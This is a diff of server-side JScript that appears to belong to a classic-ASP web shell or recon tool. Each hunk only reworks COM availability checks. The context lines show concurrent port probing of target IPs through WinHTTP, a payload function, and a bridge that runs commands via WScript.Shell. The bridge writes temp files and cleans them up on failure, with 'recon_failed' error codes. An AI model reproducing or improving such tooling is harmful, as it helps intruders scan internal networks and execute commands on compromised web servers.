@@ -41,7 +41,7 @@ if (conc > ports.length) conc = ports.length;
 var hardDeadline = t0 + clamp(argInt("d", 15000), 500, 25000);
 
 var progId = "", backend = "", isWinHttp = false, probeObj = null;
-if (typeof Server !== "undefined" && Server.CreateObject) {
+if (typeof Server !== "undefined" && Server && typeof Server.CreateObject !== "undefined") {
   try {
     probeObj = Server.CreateObject("WinHttp.WinHttpRequest.5.1");
     if (probeObj) { progId = "WinHttp.WinHttpRequest.5.1"; backend = "winhttp"; isWinHttp = true; }
@@ -57,7 +57,7 @@ if (!progId) return fail("com_unavailable", "WinHTTP/ServerXMLHTTP COM object un
 
 var host = (ip.indexOf(":") >= 0 && ip.charAt(0) !== "[") ? ("[" + ip + "]") : ip;
 var ioTimeout = timeoutMs < 300 ? timeoutMs : 300;
-var xmlHasWait = !isWinHttp && (typeof probeObj.waitForResponse === "function");
+var xmlHasWait = !isWinHttp && (typeof probeObj.waitForResponse !== "undefined");
 probeObj = null;
 
 var openSend = isWinHttp
@@ -139,7 +139,7 @@ function psbJsStr(s) {
     return o + "\"";
 }
 function psbCom(name) {
-    try { if (typeof Server !== "undefined" && Server.CreateObject) return Server.CreateObject(name); } catch (e1) {}
+    try { if (typeof Server !== "undefined" && Server && typeof Server.CreateObject !== "undefined") return Server.CreateObject(name); } catch (e1) {}
     try { if (typeof ActiveXObject !== "undefined") return new ActiveXObject(name); } catch (e2) {}
     return null;
 }
@@ -261,7 +261,7 @@ function psbPayload() {
 function psbCallBridge(bridgeAction, argsText) {
     var sh = psbCom("WScript.Shell");
     var fso = psbCom("Scripting.FileSystemObject");
-    if (!sh || typeof sh.Run !== "function" || !fso) return { ok: false, code: "com_unavailable", message: "WScript.Shell or Scripting.FileSystemObject unavailable" };
+    if (!sh || typeof sh.Run === "undefined" || !fso) return { ok: false, code: "com_unavailable", message: "WScript.Shell or Scripting.FileSystemObject unavailable" };
     if (!psbCom("ADODB.Stream")) return { ok: false, code: "com_unavailable", message: "ADODB.Stream unavailable" };
     var tmp = "";
     try { tmp = "" + fso.GetSpecialFolder(2); } catch (eTmp) { return { ok: false, code: "com_unavailable", message: "temp directory unavailable" }; }
@@ -290,7 +290,7 @@ function psbCallBridge(bridgeAction, argsText) {
         if (map["ok"] === "1") return { ok: true, map: map };
         return { ok: false, code: map["error_code"] || "recon_failed", message: map["error_message"] || "bridge failed" };
     } catch (eRun) {
-        try { if (fso && fso.DeleteFile) { try { fso.DeleteFile(inPath, true); } catch (x1) {} try { fso.DeleteFile(csPath, true); } catch (x2) {} try { fso.DeleteFile(outPath, true); } catch (x3) {} } } catch (ig) {}
+        try { if (fso && typeof fso.DeleteFile !== "undefined") { try { fso.DeleteFile(inPath, true); } catch (x1) {} try { fso.DeleteFile(csPath, true); } catch (x2) {} try { fso.DeleteFile(outPath, true); } catch (x3) {} } } catch (ig) {}
         return { ok: false, code: "com_unavailable", message: psbFirstLine(eRun && eRun.message ? eRun.message : eRun) };
     }
 }
